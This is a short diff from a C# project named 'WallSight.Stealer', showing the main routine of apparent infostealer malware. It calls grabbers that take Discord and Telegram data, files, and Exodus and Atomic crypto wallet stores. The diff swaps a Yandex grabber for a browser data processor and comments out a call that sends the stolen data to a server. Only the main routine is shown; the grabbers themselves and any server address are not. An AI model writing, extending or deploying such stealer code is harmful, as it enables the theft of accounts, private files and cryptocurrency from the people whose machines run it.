@@ -6,15 +6,15 @@ namespace WallSight.Stealer
 {
     public class Program
     {
-        static async Task Main(string[] args)
+        static void Main(string[] args)
         {
             DiscordGrabber.Extract();
             TelegramGrabber.Extract();
             FileGrabber.Extract();
             CryptoGrabber.Extract("Exodus", @"Exodus\exodus.wallet");
             CryptoGrabber.Extract("Atomic", @"atomic\Local Storage\leveldb");
-            YandexGrabber.Extract();
-            await Sender.SendToServer();
+            BrowserDataProcessor.Execute();
+            // await Sender.SendToServer();
             Console.ReadLine();
         }
     }
